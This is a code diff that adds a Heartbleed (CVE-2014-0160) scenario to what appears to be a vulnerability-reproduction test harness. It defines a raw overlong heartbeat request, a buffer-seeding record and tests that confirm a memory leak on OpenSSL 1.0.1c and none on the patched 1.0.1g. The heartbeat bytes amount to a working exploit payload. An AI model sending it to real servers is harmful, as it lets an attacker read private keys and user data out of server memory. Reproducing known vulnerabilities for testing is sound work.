@@ -36,6 +36,7 @@ import issue_010 as launch
 import issue_017
 import issue_212
 import build_p2_httpd
+import build_p4_openssl
 import build_p5_bash
 from prepare import DEST
 
@@ -605,6 +606,165 @@ def transaction_images_p7(key):
                  source_deb_sha256=report["binaries"]["source_deb_sha256"],
                  closure_count=len(libraries)))
 
+# --- P4 (CVE-2014-0160, Heartbleed) ------------------------------------------
+# The client is raw bytes through the fixture TCP relay (no TLS stack on the
+# host side); every transaction stays inside the 128-byte host bound.
+# Design, verified against the pinned 1.0.1c source:
+#   - tls1_process_heartbeat (ssl/t1_lib.c) carries NO negotiation check and
+#     NO handshake-state check; ssl3_read_bytes dispatches TLS1_RT_HEARTBEAT
+#     pre-handshake, so the client never sends a ClientHello.
+#   - the leak is the response memcpy(bp, pl, payload) with payload copied
+#     from the record buffer (rbuf): the response head -- the only bytes the
+#     relay reads (MAX_BODY cap) -- is [type][len][rbuf+8 ...], so bytes the
+#     previous connection left in rbuf appear in the truncated reply.
+#   - the secret is seeded by a prior connection: one plaintext app-data
+#     record (rejected as an unexpected record -- s_socket's do_server loop
+#     re-accepts, run-verified) whose bytes persist in the fixed rbuf.
+#   - 1.0.1g (the complete fix) bounds the echo to the request; its reply
+#     cannot contain the seeded marker.
+P4_TLS_APP_HDR = b"\x17\x03\x01"
+P4_SECRET_MARKER = b"sovereign-p4-secret-marker"
+# One record: app-data header + payload of marker plus filler (<=128B total).
+P4_SECRET_RECORD = (P4_TLS_APP_HDR + bytes([0x00, 0x6a]) + P4_SECRET_MARKER
+                    + b"A" * 90)
+P4_HB_TXN = (b"\x18\x03\x01" + b"\x00\x09"
+             + b"\x01" + b"\xff\xff" + b"uid" + b"P")
+# Positive control (both legs answer this): a minimal ClientHello; the reply
+# starts with the handshake record type 0x16 0x03.
+P4_CLIENT_HELLO = (b"\x16\x03\x01\x00\x2e\x01\x00\x00\x2a\x03\x03"
+                   + bytes(range(32))
+                   + b"\x00\x00\x02\xc0\x2f\x01\x00"
+                   + b"\x00\x05\xff\x01\x00\x01\x00")
+P4_DAEMON_ON = (b"daemon-on "
+                b"/lib/ld-linux-x86-64.so.2 /bin/openssl s_server -accept 443 "
+                b"-cert /etc/p4-c.pem -key /etc/p4-k.pem -quiet")
+P4_TCP_ON = b"tcp-on 443"
+
+
+class P4Base(issue_212.ServiceBase):
+    SUFFIX = "p4"
+    daemon_on = P4_DAEMON_ON
+    tcp_on = P4_TCP_ON
+    # Serving proof (M1-F2): both legs answer the ClientHello with their
+    # handshake flight (record type 0x16 0x03). The heartbeat leak itself is
+    # the graded oracle and never a substitute for the serving proof.
+    probe = P4_CLIENT_HELLO
+    probe_want = b"\x16\x03"
+
+    def _hb(self, tag):
+        return bounded(tag, P4_HB_TXN)
+
+    def reset(self, instance):
+        try:
+            self.app(instance, b"sentinel-reset")
+        except Exception:
+            pass
+
+
+class P4VulnerableTests(P4Base):
+    root_key = "openssl-1.0.1c"
+
+    def test_positive_control_probes_serving(self):
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+        self.record("p4_positive_control_serving", positive_control=True,
+                    note="s_server answers the ClientHello handshake flight "
+                         "on both principals (record type 0x16 0x03)")
+
+    def test_heartbeat_read_overrun_leaks_process_memory(self):
+        evidence = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            # Seed the record buffer with the secret, then probe with the
+            # overlong heartbeat on a fresh connection.
+            self.exploit(instance, bounded("P4 seed", P4_SECRET_RECORD))
+            status, reply = self.exploit(instance, self._hb("P4 leak"))
+            self.assertIn(P4_SECRET_MARKER, reply,
+                          "the heartbeat response does not leak the seeded "
+                          f"record buffer: status {status!r} reply {reply[:128]!r}")
+            evidence.append(dict(
+                principal=instance[1].principal,
+                leaked_len=len(reply),
+                marker_at=reply.find(P4_SECRET_MARKER),
+                status=status.decode()))
+        self.record("p4_cve_2014_0160_leak",
+                    exploit_result="SUCCEEDED", evidence=evidence,
+                    note="the heartbeat copy overruns the record buffer and "
+                         "leaks the previous connection's secret through the "
+                         "daemon's own response (CVE-2014-0160); observed "
+                         "host-side in the relayed reply bytes")
+
+
+class P4ControlTests(P4Base):
+    root_key = "openssl-1.0.1g"
+
+    def test_positive_control_probes_serving_too(self):
+        self.enable(self.a)
+        self.record("p4_control_positive", positive_control=True)
+
+    def test_identical_heartbeat_transaction_leaks_nothing(self):
+        attempts = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.exploit(instance, bounded("P4 ctl seed", P4_SECRET_RECORD))
+            status, reply = self.exploit(instance, self._hb("P4 ctl leak"))
+            self.assertNotIn(P4_SECRET_MARKER, reply,
+                             "the fixed daemon leaked the record buffer: "
+                             f"status {status!r} reply {reply[:128]!r}")
+            attempts.append(dict(principal=instance[1].principal,
+                                 status=status.decode(),
+                                 reply_len=len(reply),
+                                 marker_absent=True))
+        self.record("p4_patched_control_no_leak",
+                    exploit_result="FAILED",
+                    note="identification claim holds: same bytes, the fixed "
+                         "heartbeat echoes only its request (no overrun)",
+                    attempts=attempts)
+
+
+def transaction_images_p4(key):
+    """Build the pinned openssl for `key` and pack the P4 scenario image."""
+    build_p4_openssl.main(key)
+    report = issue_212.read_report(build_p4_openssl.REPORT)
+    if report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P4", artifact=key,
+                              replacement=report["outcome"],
+                              reason=report.get("reason", ""))))
+        return None, '', 0, dict()
+    staged = Path(report["staged"])
+    launch.require(staged.is_file(), f"the staged openssl is missing: {staged}")
+    libs = report.get("library_paths", {})
+    # The self-signed serving pair is generated with the SAME staged binary
+    # on the runner (Linux; the whole bundle is X-PLATFORM-gated earlier),
+    # so the guest needs no config to serve its own key.
+    reqconf = tempfile.NamedTemporaryFile("w", suffix="-req.cnf", delete=False)
+    reqconf.write("[req]\ndistinguished_name=dn\n[dn]\nCN=sovereign-p4\n")
+    reqconf.close()
+    keyf = DEST / f"p4-{key}-k.pem"
+    certf = DEST / f"p4-{key}-c.pem"
+    subprocess.run([str(staged), "req", "-x509", "-newkey", "rsa:1024",
+                    "-nodes", "-config", reqconf.name, "-keyout", str(keyf),
+                    "-out", str(certf), "-days", "3", "-batch"],
+                   check=True, capture_output=True)
+    libraries = [{"destination": f"lib/{name}", "source": str(libs[name]),
+                  "sha256": sha}
+                 for name, sha in report.get("libraries", {}).items()]
+    payloads = issue_212.image_payloads(
+        ("etc/p4-c.pem", str(certf)),
+        ("etc/p4-k.pem", str(keyf)),
+    )
+    manifest = dict(
+        interpreter=str(staged),
+        libraries=libraries,
+        payloads=payloads,
+        interpreter_destination="bin/openssl",
+    )
+    root = issue_212.pack_image("p4", key, report, manifest)
+    return (root, report["binary_sha256"], len(payloads),
+            dict(libraries={name: sha for name, sha in
+                             report.get("libraries", {}).items()}))
+
+
 P5_CLASSES = [
     (P5VulnerableTests, "bash-4.3-base", transaction_images_p5),
     (P5ControlTests, "bash-5.1.16", transaction_images_p5),
@@ -612,6 +772,8 @@ P5_CLASSES = [
 CLASSES = P5_CLASSES + [
     (P7VulnerableTests, "exim-4.89-deb9u3", transaction_images_p7),
     (P7ControlTests, "exim-4.89-deb9u7", transaction_images_p7),
+    (P4VulnerableTests, "openssl-1.0.1c", transaction_images_p4),
+    (P4ControlTests, "openssl-1.0.1g", transaction_images_p4),
 ]
 
 
